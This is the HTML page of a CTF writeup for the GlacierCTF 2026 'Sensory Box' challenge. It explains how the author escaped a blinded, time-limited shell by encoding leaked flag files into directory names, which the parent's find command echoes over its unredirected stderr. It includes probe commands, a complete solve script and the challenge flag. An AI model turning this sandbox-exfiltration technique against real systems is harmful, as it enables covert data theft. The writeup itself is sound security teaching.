@@ -1,0 +1,299 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Sensory Box · GlacierCTF 2026 writeup · NxT_CTFs</title>
+<meta name="description" content="Each box gives three seconds of a /bin/sh with stdout and stderr discarded, but a child process inherits an unredirected stderr back to the socket; that channel shows the setup script never deleted the plaintext prize slices from /tmp/prize_slices." />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="../images/brand/logo-96.webp" type="image/webp" />
+<link rel="canonical" href="https://happycppd.github.io/NxTWebsite/writeups/sensory-box.html">
+<meta property="og:site_name" content="NxT_CTFs">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Sensory Box · GlacierCTF 2026 writeup · NxT_CTFs">
+<meta property="og:description" content="Each box gives three seconds of a /bin/sh with stdout and stderr discarded, but a child process inherits an unredirected stderr back to the socket; that channel shows the setup script never deleted the plaintext prize slices from /tmp/prize_slices.">
+<meta property="og:url" content="https://happycppd.github.io/NxTWebsite/writeups/sensory-box.html">
+<meta property="og:image" content="https://happycppd.github.io/NxTWebsite/images/brand/logo-v2.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="../fonts/atkinson-next-400-latin.woff2" as="font" type="font/woff2" crossorigin />
+<link rel="stylesheet" href="../css/fonts.css?v=aff0b62d" />
+<link rel="stylesheet" href="../css/base.css?v=5cd8b2cd" />
+<link rel="stylesheet" href="../css/components.css?v=bd96f0f5" />
+<link rel="stylesheet" href="../css/pages.css?v=dc8e60f9" />
+<script>document.documentElement.classList.add('js');</script>
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="top">
+  <div class="wrap">
+    <a class="brand" href="../index.html"><img src="../images/brand/logo-96.webp" alt="" width="34" height="34" />NxT_CTFs</a>
+    <nav aria-label="Main">
+      <ul>
+        <li><a href="../writeups.html" aria-current="page">Writeups</a></li>
+        <li><a href="../events/index.html">Events</a></li>
+        <li><a href="../index.html#team">Team</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+<main class="page-main" id="main">
+  <div class="wrap">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../writeups.html">Writeups</a><span aria-hidden="true">&nbsp;/&nbsp;</span><a href="../events/glacierctf-2026.html">GlacierCTF 2026</a><span aria-hidden="true">&nbsp;/&nbsp;</span><span>Sensory Box</span></nav>
+  <div class="wu" id="wu" data-level="hints" style="margin-top:20px">
+    <article class="wu-main">
+      <header class="wu-head">
+        <h1>Sensory Box</h1>
+        <p class="wu-deck">Blind shell, leaked stderr, plaintext left in /tmp</p>
+        <dl class="facts">
+          <div><dt>Event</dt><dd><a href="../events/glacierctf-2026.html">GlacierCTF 2026</a></dd></div>
+          <div><dt>Category</dt><dd>Misc</dd></div>
+          <div><dt>Difficulty</dt><dd>Medium for us<span class="meta" title="Finding the one output channel from a blind shell is the trick; the rest is reading files.">Rated by team</span></dd></div>
+          
+        </dl>
+        <div class="brief"><p>Oh, a carneval is making a stop near you with amazing rides!
+Lurking in a dark corner though there is this weird guy with a gigantic
+collection of dice and a few sensory boxes. The prize for guessing
+all dice correct should be of unimaginable worth, he claims, and offers
+you a chance. Can you guess all the dice correctly to get the full prize?</p>
+<p>nc challs.glacierctf.com 13377</p>
+</div>
+      </header>
+
+      <section class="tldr" id="tldr" aria-labelledby="tldr-h" data-spoil="solution">
+        <h2 class="sech" id="tldr-h">TL;DR</h2>
+        <p>Each box gives three seconds of a /bin/sh with stdout and stderr discarded, but a child process inherits an unredirected stderr back to the socket; that channel shows the setup script never deleted the plaintext prize slices from /tmp/prize_slices.</p>
+      </section>
+
+      <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
+
+      <section id="path" data-spoil="solution">
+        <div class="path-h"><h2 class="sech">Attack path</h2><p class="muted small">Follow the route from first look to the flag. Select a stop to jump to that section.</p></div>
+        <ol class="route route-h" style="--n:4">
+          <li><a class="stop" href="#the-challenge" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">1</text></svg><span class="lbl">The challenge</span></a></li>
+          <li><a class="stop" href="#squeezing-output-out-of-a-blind-shell" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">2</text></svg><span class="lbl">Squeezing output out of a blind shell</span></a></li>
+          <li><a class="stop" href="#the-channel-a-subprocess-that-forgot-to-redirect-stderr" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">3</text></svg><span class="lbl">The channel: a subprocess that forgot to redirect stderr</span></a></li>
+          <li><a class="stop" href="#solve" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">4</text></svg><span class="lbl">Solve</span></a></li>
+        </ol>
+      </section>
+
+      <div class="prose" id="wuBody" data-spoil="solution">
+<h2 id="the-challenge"><a class="wu-anchor" href="#the-challenge" aria-hidden="true">#</a>The challenge</h2>
+<p><code>sensory_box.py</code> sets up six boxes. Each one holds a <code>dice.txt</code> reading <code>I am a N-sided dice!</code> and a <code>prize.age</code>, an age-encrypted sixth of the flag. The dice are random, <code>secrets.randbelow(el) + 1</code> over the sizes <code>[10, 1000, 10000, 100000, 65535, 2**32-1]</code>.</p>
+<p>Every box runs the same loop. You get three seconds of a <code>/bin/sh</code> whose cwd is that box&#39;s directory, then you type a guess. Guess right and it prints that slice&#39;s age private key. After six boxes it hands you a base64 tar.xz of all the <code>dice.txt</code> and <code>prize.age</code> files, on the condition that everything under <code>/boxes</code> still matches a sha256 snapshot taken at boot. Touch a file and the run ends with <code>Hey, thief, give me my dice back!</code> instead.</p>
+<p>The shell is the point, and it is blind:</p>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">proc = subprocess.Popen(</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">        [<span class="hljs-string">&quot;/bin/sh&quot;</span>],</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">        cwd=box_path(dice), close_fds=<span class="hljs-literal">True</span>, process_group=<span class="hljs-number">0</span>)</span></span></code></pre>
+      
+    </figure><p>The source says so itself: with <code>DEBUG = True</code> the shell is not blinded and the time limit goes away. In production both streams are <code>DEVNULL</code> and the process group is SIGKILLed after three seconds, with the code sleeping out any remainder if the shell exits early, so timing does not leak either.</p>
+<h2 id="squeezing-output-out-of-a-blind-shell"><a class="wu-anchor" href="#squeezing-output-out-of-a-blind-shell" aria-hidden="true">#</a>Squeezing output out of a blind shell</h2>
+<p>My first guess was that a shell with its stdout on <code>/dev/null</code> might still be sharing my connection, so <code>echo x &gt;&amp;0</code> should come back to me. It does not. Those three probes are worth keeping, because the same ones apply to any &quot;blind shell&quot; challenge.</p>
+<p>The awkward part is that a command that failed and a command that ran but printed nothing look identical from here. I needed an <button type="button" class="wu-gloss" data-def="In an exploit, anything that answers a single yes/no question about hidden state, one query at a time.">oracle</button> before trusting any probe result. The boot snapshot gets compared against a second snapshot at the very end, so making the shell append to a box file flips the ending from the tar to the thief branch:</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">s.sendall(<span class="hljs-string">f&quot;<span class="hljs-subst">{cond}</span> &amp;&amp; echo TAMPER &gt;&gt; dice.txt\n&quot;</span>.encode())</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-comment"># ... answer all six prompts, then look for &quot;thief&quot; instead of the tar</span></span></span></code></pre>
+      
+    </figure><p>I checked the oracle with <code>true</code> and <code>false</code> before using it, since one misquoted probe would have looked like a closed channel. Each real probe then cost a connection:</p>
+<ul>
+<li><code>echo A &gt;&amp;0</code> came back empty, and <code>os.fstat(0)</code> confirms fd 0 is not a socket (<code>S_ISSOCK</code> is false). It is a pipe, and the write end of that pipe lives outside the jail, so echoing on my own connection is out.</li>
+<li>Writing into the parent Python&#39;s stdout with <code>/proc/$PPID/fd/1</code> also came back empty. <code>$PPID</code> is right, but that stdout is an anonymous pipe, and you cannot reopen an anonymous pipe or socket through <code>/proc/&lt;pid&gt;/fd/N</code>.</li>
+<li><code>socket.create_connection((&quot;1.1.1.1&quot;, 80), 1)</code> failed and <code>socket.gethostbyname(&quot;google.com&quot;)</code> failed. No egress, no DNS, so no beaconing a flag out either.</li>
+</ul>
+<p>At that point it looked like there was no output path at all, which is the cue to stop staring at my end of the pipe and look at what Python itself writes.</p>
+<h2 id="the-channel-a-subprocess-that-forgot-to-redirect-stderr"><a class="wu-anchor" href="#the-channel-a-subprocess-that-forgot-to-redirect-stderr" aria-hidden="true">#</a>The channel: a subprocess that forgot to redirect stderr</h2>
+<p>The integrity snapshot is this:</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">get_boxes_content</span>() -&gt; <span class="hljs-built_in">bytes</span>:</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    <span class="hljs-keyword">return</span> subprocess.check_output(<span class="hljs-string">&quot;find /boxes -type f | sort | xargs sha256sum&quot;</span>, shell=<span class="hljs-literal">True</span>)</span></span></code></pre>
+      
+    </figure><p><code>check_output</code> sets <code>stdout=PIPE</code> and leaves <code>stderr</code> unset, so stderr is inherited, and Python&#39;s stderr is my socket. Anything <code>find</code> or <code>sha256sum</code> complains about lands in my terminal. I cannot write to Python&#39;s stdout, but I can plant something for the pipeline to complain about.</p>
+<p><code>find</code> prints <code>&lt;path&gt;: Permission denied</code> for a directory it cannot descend into, path included. So the payload goes in the name:</p>
+<figure class="wu-code" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">import</span> os, glob, base64</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">d = <span class="hljs-string">b&quot;&quot;</span>.join(<span class="hljs-built_in">open</span>(f, <span class="hljs-string">&quot;rb&quot;</span>).read() <span class="hljs-keyword">for</span> f <span class="hljs-keyword">in</span> <span class="hljs-built_in">sorted</span>(glob.glob(<span class="hljs-string">&quot;/tmp/prize_slices/*&quot;</span>)))</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">s = base64.urlsafe_b64encode(d).decode()</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">0</span>, <span class="hljs-built_in">len</span>(s), <span class="hljs-number">180</span>):</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    n = <span class="hljs-string">&quot;/boxes/box_01/x%02d_%s&quot;</span> % (i // <span class="hljs-number">180</span>, s[i:i+<span class="hljs-number">180</span>])</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">    os.mkdir(n); os.chmod(n, <span class="hljs-number">0</span>)</span></span></code></pre>
+      
+    </figure><p>A directory, not a file. A file would show up in <code>find -type f</code> and change the snapshot, ending the run on the thief branch before the tar. A mode 000 directory stays out of the <code>-type f</code> listing, the snapshot still matches, and <code>find</code> still tries to descend into it and reports the name. The leak arrives on the final snapshot call, which runs before the thief check.</p>
+<p>The data never needed the guessing game at all. The script writes the plaintext slices to <code>/tmp/prize_slices/prize_0N.txt</code>, encrypts copies into the boxes, and never cleans up the plaintext. Concatenating those six files is the flag, sitting in the jail the whole time.</p>
+<h2 id="solve"><a class="wu-anchor" href="#solve" aria-hidden="true">#</a>Solve</h2>
+<p>The helper gets base64&#39;d and dropped into <code>/tmp</code> so the quoting stays readable. It runs inside box 1&#39;s three seconds, and the guesses are throwaway.</p>
+<figure class="wu-code is-collapsible" data-lines="53">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">#!/usr/bin/env python3</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">import</span> socket, subprocess, re, time, base64</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">HOST, PORT = <span class="hljs-string">&quot;challs.glacierctf.com&quot;</span>, <span class="hljs-number">13377</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">HELPER = <span class="hljs-string">r&#x27;&#x27;&#x27;</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-string">import os, glob, base64</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-string">d = b&quot;&quot;.join(open(f, &quot;rb&quot;).read() for f in sorted(glob.glob(&quot;/tmp/prize_slices/*&quot;)))</span></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"><span class="hljs-string">s = base64.urlsafe_b64encode(d).decode()</span></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc"><span class="hljs-string">os.makedirs(&quot;/boxes/box_01&quot;, exist_ok=True)</span></span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc"><span class="hljs-string">for i in range(0, len(s), 180):</span></span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc"><span class="hljs-string">    n = &quot;/boxes/box_01/x%02d_%s&quot; % (i // 180, s[i:i+180])</span></span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"><span class="hljs-string">    os.mkdir(n); os.chmod(n, 0)</span></span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc"><span class="hljs-string">&#x27;&#x27;&#x27;</span></span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">ru</span>(<span class="hljs-params">s, tok, t=<span class="hljs-number">25</span></span>):</span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc">    s.settimeout(t); buf = <span class="hljs-string">b&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc">    <span class="hljs-keyword">while</span> tok <span class="hljs-keyword">not</span> <span class="hljs-keyword">in</span> buf:</span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc">        <span class="hljs-keyword">try</span>: d = s.recv(<span class="hljs-number">4096</span>)</span></span>
+<span class="wu-line" data-line="20"><span class="wu-ln">20</span><span class="wu-lc">        <span class="hljs-keyword">except</span> socket.timeout: <span class="hljs-keyword">break</span></span></span>
+<span class="wu-line" data-line="21"><span class="wu-ln">21</span><span class="wu-lc">        <span class="hljs-keyword">if</span> <span class="hljs-keyword">not</span> d: <span class="hljs-keyword">break</span></span></span>
+<span class="wu-line" data-line="22"><span class="wu-ln">22</span><span class="wu-lc">        buf += d</span></span>
+<span class="wu-line" data-line="23"><span class="wu-ln">23</span><span class="wu-lc">    <span class="hljs-keyword">return</span> buf</span></span>
+<span class="wu-line" data-line="24"><span class="wu-ln">24</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="25"><span class="wu-ln">25</span><span class="wu-lc">s = socket.create_connection((HOST, PORT))</span></span>
+<span class="wu-line" data-line="26"><span class="wu-ln">26</span><span class="wu-lc">banner = ru(s, <span class="hljs-string">b&quot;Solution? &quot;</span>)                       <span class="hljs-comment"># kCTF proof-of-work</span></span></span>
+<span class="wu-line" data-line="27"><span class="wu-ln">27</span><span class="wu-lc">tok = re.search(<span class="hljs-string">rb&quot;s\.[A-Za-z0-9+/=._-]+&quot;</span>, banner).group(<span class="hljs-number">0</span>).decode()</span></span>
+<span class="wu-line" data-line="28"><span class="wu-ln">28</span><span class="wu-lc">sol = subprocess.check_output([<span class="hljs-string">&quot;python3&quot;</span>, <span class="hljs-string">&quot;kctf-pow.py&quot;</span>, <span class="hljs-string">&quot;solve&quot;</span>, tok]).decode().splitlines()[-<span class="hljs-number">1</span>]</span></span>
+<span class="wu-line" data-line="29"><span class="wu-ln">29</span><span class="wu-lc">s.sendall(sol.encode() + <span class="hljs-string">b&quot;\n&quot;</span>)</span></span>
+<span class="wu-line" data-line="30"><span class="wu-ln">30</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="31"><span class="wu-ln">31</span><span class="wu-lc">setup = <span class="hljs-string">&quot;python3 -c \&quot;import base64;open(&#x27;/tmp/h.py&#x27;,&#x27;wb&#x27;).write(base64.b64decode(&#x27;%s&#x27;))\&quot;\n&quot;</span> \</span></span>
+<span class="wu-line" data-line="32"><span class="wu-ln">32</span><span class="wu-lc">        % base64.b64encode(HELPER.encode()).decode()</span></span>
+<span class="wu-line" data-line="33"><span class="wu-ln">33</span><span class="wu-lc">ru(s, <span class="hljs-string">b&quot;GO!&quot;</span>)                                       <span class="hljs-comment"># box 1 sense window is open</span></span></span>
+<span class="wu-line" data-line="34"><span class="wu-ln">34</span><span class="wu-lc">s.sendall((setup + <span class="hljs-string">&quot;python3 /tmp/h.py\n&quot;</span>).encode())</span></span>
+<span class="wu-line" data-line="35"><span class="wu-ln">35</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="36"><span class="wu-ln">36</span><span class="wu-lc">out = <span class="hljs-string">b&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="37"><span class="wu-ln">37</span><span class="wu-lc"><span class="hljs-keyword">for</span> _ <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">6</span>):</span></span>
+<span class="wu-line" data-line="38"><span class="wu-ln">38</span><span class="wu-lc">    out += ru(s, <span class="hljs-string">b&quot;What is your guess? &quot;</span>)</span></span>
+<span class="wu-line" data-line="39"><span class="wu-ln">39</span><span class="wu-lc">    s.sendall(<span class="hljs-string">b&quot;1\n&quot;</span>)</span></span>
+<span class="wu-line" data-line="40"><span class="wu-ln">40</span><span class="wu-lc">end = time.time() + <span class="hljs-number">8</span></span></span>
+<span class="wu-line" data-line="41"><span class="wu-ln">41</span><span class="wu-lc">s.settimeout(<span class="hljs-number">3</span>)</span></span>
+<span class="wu-line" data-line="42"><span class="wu-ln">42</span><span class="wu-lc"><span class="hljs-keyword">while</span> time.time() &lt; end:</span></span>
+<span class="wu-line" data-line="43"><span class="wu-ln">43</span><span class="wu-lc">    <span class="hljs-keyword">try</span>:</span></span>
+<span class="wu-line" data-line="44"><span class="wu-ln">44</span><span class="wu-lc">        d = s.recv(<span class="hljs-number">8192</span>)</span></span>
+<span class="wu-line" data-line="45"><span class="wu-ln">45</span><span class="wu-lc">        <span class="hljs-keyword">if</span> <span class="hljs-keyword">not</span> d: <span class="hljs-keyword">break</span></span></span>
+<span class="wu-line" data-line="46"><span class="wu-ln">46</span><span class="wu-lc">        out += d</span></span>
+<span class="wu-line" data-line="47"><span class="wu-ln">47</span><span class="wu-lc">    <span class="hljs-keyword">except</span> socket.timeout: <span class="hljs-keyword">pass</span></span></span>
+<span class="wu-line" data-line="48"><span class="wu-ln">48</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="49"><span class="wu-ln">49</span><span class="wu-lc">txt = out.decode(errors=<span class="hljs-string">&quot;replace&quot;</span>)</span></span>
+<span class="wu-line" data-line="50"><span class="wu-ln">50</span><span class="wu-lc">chunks = {<span class="hljs-built_in">int</span>(m.group(<span class="hljs-number">1</span>)): m.group(<span class="hljs-number">2</span>)</span></span>
+<span class="wu-line" data-line="51"><span class="wu-ln">51</span><span class="wu-lc">          <span class="hljs-keyword">for</span> m <span class="hljs-keyword">in</span> re.finditer(<span class="hljs-string">r&quot;/boxes/box_01/x(\d{2})_([A-Za-z0-9_\-]+)&quot;</span>, txt)}</span></span>
+<span class="wu-line" data-line="52"><span class="wu-ln">52</span><span class="wu-lc">blob = base64.urlsafe_b64decode(<span class="hljs-string">&quot;&quot;</span>.join(chunks[i] <span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">sorted</span>(chunks)))</span></span>
+<span class="wu-line" data-line="53"><span class="wu-ln">53</span><span class="wu-lc"><span class="hljs-built_in">print</span>(blob.decode())</span></span></code></pre>
+      <button type="button" class="wu-code-more" aria-expanded="false" data-more="+41 lines" data-less="show less">+41 lines</button>
+    </figure><p>Output:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-text">find: '/boxes/box_01/x00_Z2N0Zns3MHVjaF9ncjQ1NV90MHVjSF9kMWMzX3QwdWNoXzR0MW0zfQ': Permission denied
+PRIZE=gctf{…}</code></pre>
+      
+    </figure><p>The proof-of-work solver is <code>kctf-pow.py</code> from <code>https://goo.gle/kctf-pow</code>.</p>
+<h2 id="takeaway"><a class="wu-anchor" href="#takeaway" aria-hidden="true">#</a>Takeaway</h2>
+<p>&quot;Blinded&quot; means the child&#39;s stdio got redirected, not that the process is quiet. When all my own file descriptors are closed off, the parent&#39;s next subprocess call is worth checking: anything that pipes stdout but forgets stderr is a way back out, and an error message that quotes a filename carries as much data as you can fit in a filename. The other habit that paid off here was reading what got encrypted. The plaintext was still in <code>/tmp</code>, so the guessing game was optional.</p>
+
+      </div>
+
+      <section class="flagbox" id="flag-sec" aria-labelledby="flag-h">
+        <h2 class="sech" id="flag-h">Flag</h2>
+        <p class="muted small">Hidden until you ask for it, so reading the writeup does not spoil the answer.</p>
+        <div class="flagrow">
+          <button class="btn btn-primary" type="button" id="reveal">Reveal flag</button>
+          <code class="flagval" id="flagval" hidden>gctf{70uch_gr455_t0ucH_d1c3_t0uch_4t1m3}</code>
+          <button class="btn btn-ghost" type="button" id="copy" hidden>Copy flag</button>
+        </div>
+        <details class="flag-fallback"><summary>Show the flag</summary><code class="flagval">gctf{70uch_gr455_t0ucH_d1c3_t0uch_4t1m3}</code></details>
+      </section>
+
+      <section class="related" aria-labelledby="rel-h">
+          <h2 class="sech" id="rel-h">Related writeups</h2>
+          <div class="frame"><ul class="wlist">
+            <li><a href="level-0-first-fragment.html"><span class="wt">Level 0: First Fragment</span><span class="ws">QR code split into 3x3 tiles</span><span class="wm">Misc, ByteMe CTF 26</span></a></li>
+            <li><a href="cold-chain.html"><span class="wt">Cold Chain</span><span class="ws">Fixing a refrigeration controller that fights back</span><span class="wm">Misc, HICyberCon CTF 2026</span></a></li>
+            <li><a href="level-1-shattered-memories.html"><span class="wt">Level 1: Shattered Memories</span><span class="ws">rotated 4x4 QR tiles</span><span class="wm">Misc, ByteMe CTF 26</span></a></li>
+          </ul></div>
+        </section>
+      <nav class="pn" aria-label="More from GlacierCTF 2026">
+          <a href="orbital-privacy-screwer.html"><span>Previous</span><b>Orbital Privacy Screwer</b></a>
+          <a href="mircosoft.html"><span>Next</span><b>mircosoft</b></a>
+        </nav>
+    </article>
+
+    <aside class="rail" aria-label="Writeup tools">
+      <div class="rail-box spoil-box">
+        <fieldset class="spoil">
+          <legend>How much to show</legend>
+          <div class="seg">
+            <label><input type="radio" name="lvl" value="none">None</label>
+            <label><input type="radio" name="lvl" value="hints" checked>Hints</label>
+            <label><input type="radio" name="lvl" value="all">Everything</label>
+          </div>
+          <p class="meta" id="lvlHelp" aria-live="polite"></p>
+        </fieldset>
+      </div>
+      <nav class="rail-box tocbox" aria-labelledby="toc-h">
+        <h2 id="toc-h">On this page</h2>
+        <ul class="toc">
+            <li><a href="#tldr">TL;DR</a></li>
+            <li><a href="#the-challenge">The challenge</a></li>
+            <li><a href="#squeezing-output-out-of-a-blind-shell">Squeezing output out of a blind shell</a></li>
+            <li><a href="#the-channel-a-subprocess-that-forgot-to-redirect-stderr">The channel: a subprocess that forgot to redirect stderr</a></li>
+            <li><a href="#solve">Solve</a></li>
+            <li><a href="#takeaway">Takeaway</a></li>
+            <li><a href="#flag-sec">Flag</a></li>
+          </ul>
+      </nav>
+    </aside>
+  </div>
+  </div>
+</main>
+
+<footer class="foot">
+  <div class="wrap">
+    <div>
+      <a href="../index.html" class="foot-brand"><img src="../images/brand/logo-96.webp" alt="" width="28" height="28" />NxT_CTFs</a>
+      <p>A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="foot-links">
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+    <div class="foot-bottom">
+      <span>&copy; 2026 NxT_CTFs. Break things. Capture flags.</span>
+      
+    </div>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=e6b95de2" defer></script>
+<script src="../js/writeup.js?v=6e543b59" defer></script>
+</body>
+</html>
